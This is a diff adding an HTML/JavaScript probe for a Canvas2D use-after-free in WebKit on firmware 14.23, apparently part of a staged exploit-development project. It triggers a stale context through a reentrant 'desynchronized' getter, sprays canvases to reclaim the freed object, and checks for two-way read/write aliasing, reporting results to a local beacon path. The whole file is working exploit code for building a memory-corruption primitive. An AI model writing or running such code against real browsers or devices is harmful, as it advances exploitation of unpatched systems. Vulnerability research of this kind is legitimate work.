@@ -1,0 +1,209 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width">
+<title>F3 canvas discriminator</title>
+</head>
+<body style="margin:0;background:#000">
+<pre id="log" style="position:fixed;inset:0;overflow:auto;margin:0;padding:8px;box-sizing:border-box;background:#000;color:#0f0;font:13px monospace;white-space:pre-wrap"></pre>
+<script>
+/* F3: Canvas2D desynchronized-getter UAF discriminator for FW 14.23.
+   Adapted from probes/phase13_webkit/p553-canvas-uaf-write-confirm.js.
+
+   Why this exists: p553's WRITE-OK step (write via stale wrapper, read
+   back via the SAME wrapper) fires on a perfectly live context — it is a
+   self-readback, not evidence of aliasing. The only diagnostic signals
+   are ALIAS-FOUND (a spray canvas shows values written through the stale
+   wrapper) and REVERSE-OK (writes through a spray canvas are visible
+   through the stale wrapper). This probe labels the self-readback
+   explicitly (F3-SELFREADBACK, non-diagnostic) and emits one final
+   F3-VERDICT beacon: PATCHED | NORECLAIM | ALIAS_ONLY | RW_CONFIRMED.
+
+   Tunables: ?spray=N (default 80), ?rounds=N (default 3; a round retries
+   the trigger on a fresh canvas after NORECLAIM), ?hold=ms (pause between
+   rounds, default 1500).
+   Beacon prefix: F3-. */
+
+var Q = {};
+location.search.replace(/[?&]([^=&]+)=([^&]*)/g, function (_, k, v) { Q[k] = v; });
+var SPRAY = Math.max(8, Math.min(2000, parseInt(Q.spray, 10) || 80));
+var ROUNDS = Math.max(1, Math.min(10, parseInt(Q.rounds, 10) || 3));
+var HOLD = Math.max(0, Math.min(10000, parseInt(Q.hold, 10) || 1500));
+
+var logEl = document.getElementById('log');
+function emit(tag, msg) {
+  var line = tag + ' ' + msg;
+  logEl.textContent += line + '\n';
+  try {
+    new Image().src = '/beacon/F3-' + encodeURIComponent(tag) +
+      '?d=' + encodeURIComponent(String(msg).slice(0, 350));
+  } catch (e) {}
+}
+
+var retained = [];
+emit('START', 'ua=' + navigator.userAgent.slice(0, 90) +
+  '|spray=' + SPRAY + '|rounds=' + ROUNDS);
+
+/* Sentinel transform written into every spray canvas (unique per round). */
+function sentinel(r) {
+  return { a: 11.110011 + r, b: 22.220022 + r, c: 33.330033 + r,
+           d: 44.440044 + r, e: 55.550055 + r, f: 66.660066 + r };
+}
+/* Write values pushed through the stale wrapper (unique per round). */
+function writevals(r) {
+  return { a: 99.001 + r, b: 88.002 + r, c: 77.003 + r,
+           d: 66.004 + r, e: 55.005 + r, f: 44.006 + r };
+}
+function close(x, y) { return Math.abs(x - y) < 0.0001; }
+function matEq(m, v) {
+  return m && close(m.a, v.a) && close(m.b, v.b) && close(m.c, v.c) &&
+    close(m.d, v.d) && close(m.e, v.e) && close(m.f, v.f);
+}
+
+function oneRound(r) {
+  return new Promise(function (resolve) {
+    var canvas = document.createElement('canvas');
+    canvas.width = 1; canvas.height = 1;
+    document.body.appendChild(canvas);
+    retained.push(canvas);
+
+    var inner = null, getterFired = 0;
+    var opts = {};
+    Object.defineProperty(opts, 'desynchronized', {
+      get: function () {
+        getterFired++;
+        if (getterFired === 1) inner = canvas.getContext('2d');
+        return false;
+      },
+      enumerable: true
+    });
+
+    var outer = null;
+    try {
+      outer = canvas.getContext('2d', opts);
+    } catch (e) {
+      emit('R' + r + '-ERR', 'getContext threw: ' + e);
+      resolve('ERROR');
+      return;
+    }
+    retained.push(outer, inner);
+
+    emit('R' + r + '-TRIGGER', 'getter=' + getterFired +
+      '|inner=' + !!inner + '|outer=' + !!outer +
+      '|same=' + (outer === inner));
+
+    /* PATCHED discriminator: patched WebKit returns the cached context,
+       so the reentrant getContext cannot produce a distinct wrapper. */
+    if (!inner || outer === inner) {
+      emit('R' + r + '-PATCHED', 'no distinct wrapper — entry appears patched');
+      resolve('PATCHED');
+      return;
+    }
+
+    /* Spray same-type contexts with the round sentinel. */
+    var sent = sentinel(r), sprayCtx = [];
+    for (var i = 0; i < SPRAY; i++) {
+      var c = document.createElement('canvas');
+      c.width = 1; c.height = 1;
+      var ctx = c.getContext('2d');
+      if (ctx) {
+        ctx.setTransform(sent.a, sent.b, sent.c, sent.d, sent.e, sent.f);
+        sprayCtx.push(ctx);
+        retained.push(c, ctx);
+      }
+    }
+    emit('R' + r + '-SPRAYED', 'n=' + sprayCtx.length);
+
+    /* CHANNEL: stale wrapper must read the spray sentinel. */
+    var m = null;
+    try { m = inner.getTransform(); } catch (e) {}
+    if (!m) {
+      emit('R' + r + '-READ-FAIL', 'getTransform null');
+      resolve('NORECLAIM');
+      return;
+    }
+    emit('R' + r + '-MATRIX', 'a=' + m.a + ' b=' + m.b + ' c=' + m.c +
+      ' d=' + m.d + ' e=' + m.e + ' f=' + m.f);
+    if (!matEq(m, sent)) {
+      emit('R' + r + '-NORECLAIM', 'sentinel mismatch with ' + sprayCtx.length + ' canvases');
+      resolve('NORECLAIM');
+      return;
+    }
+    emit('R' + r + '-CHANNEL-OK', 'stale wrapper reads spray sentinel');
+
+    /* WRITE through stale wrapper. Readback is NON-DIAGNOSTIC here:
+       a live context would pass this same test. */
+    var wv = writevals(r);
+    try {
+      inner.setTransform(wv.a, wv.b, wv.c, wv.d, wv.e, wv.f);
+    } catch (e) {
+      emit('R' + r + '-WRITE-ERR', String(e));
+      resolve('ALIAS_ONLY');
+      return;
+    }
+    var m2 = null;
+    try { m2 = inner.getTransform(); } catch (e) {}
+    emit('R' + r + '-SELFREADBACK', 'a=' + (m2 && m2.a) + ' b=' + (m2 && m2.b) +
+      ' (non-diagnostic — a live context passes this too)');
+
+    /* ALIAS: any spray canvas showing the written values? */
+    var aliasIdx = -1;
+    for (var j = 0; j < sprayCtx.length; j++) {
+      try {
+        var sm = sprayCtx[j].getTransform();
+        if (matEq(sm, wv)) { aliasIdx = j; break; }
+      } catch (e) {}
+    }
+    if (aliasIdx === -1) {
+      emit('R' + r + '-ALIAS-NONE', 'no spray canvas shows written values');
+      resolve('ALIAS_ONLY');
+      return;
+    }
+    emit('R' + r + '-ALIAS-FOUND', 'spray[' + aliasIdx + '] shows written values');
+
+    /* REVERSE: write through the alias, read through the stale wrapper. */
+    var rv = { a: 1.23 + r, b: 4.56 + r, c: 7.89 + r,
+               d: 10.11 + r, e: 12.13 + r, f: 14.15 + r };
+    try {
+      sprayCtx[aliasIdx].setTransform(rv.a, rv.b, rv.c, rv.d, rv.e, rv.f);
+      var rm = inner.getTransform();
+      emit('R' + r + '-REVERSE-READ', 'a=' + (rm && rm.a) + ' b=' + (rm && rm.b));
+      if (matEq(rm, rv)) {
+        emit('R' + r + '-REVERSE-OK', 'FULL BIDIRECTIONAL R/W CONFIRMED');
+        /* Property-level aliasing, only meaningful once REVERSE passed. */
+        try {
+          inner.lineWidth = 31337.5;
+          var a = sprayCtx[aliasIdx];
+          emit('R' + r + '-PROP-ALIAS', 'stale.lineWidth=' + inner.lineWidth +
+            '|alias.lineWidth=' + a.lineWidth +
+            '|alias.globalAlpha=' + a.globalAlpha);
+        } catch (e) {}
+        resolve('RW_CONFIRMED');
+        return;
+      }
+      emit('R' + r + '-REVERSE-MISS', 'alias write not visible through stale');
+      resolve('ALIAS_ONLY');
+    } catch (e) {
+      emit('R' + r + '-REVERSE-ERR', String(e));
+      resolve('ALIAS_ONLY');
+    }
+  });
+}
+
+(async function () {
+  var worst = null;
+  var rank = { RW_CONFIRMED: 4, ALIAS_ONLY: 3, NORECLAIM: 2, PATCHED: 1, ERROR: 0 };
+  for (var r = 1; r <= ROUNDS; r++) {
+    var v = await oneRound(r);
+    if (!worst || rank[v] > rank[worst]) worst = v;
+    if (v === 'PATCHED') { worst = 'PATCHED'; break; }
+    if (r < ROUNDS) await new Promise(function (res) { setTimeout(res, HOLD); });
+  }
+  emit('VERDICT', worst);
+  emit('ALIVE', 'probe completed');
+  window.__f3 = retained;
+})();
+</script>
+</body>
+</html>
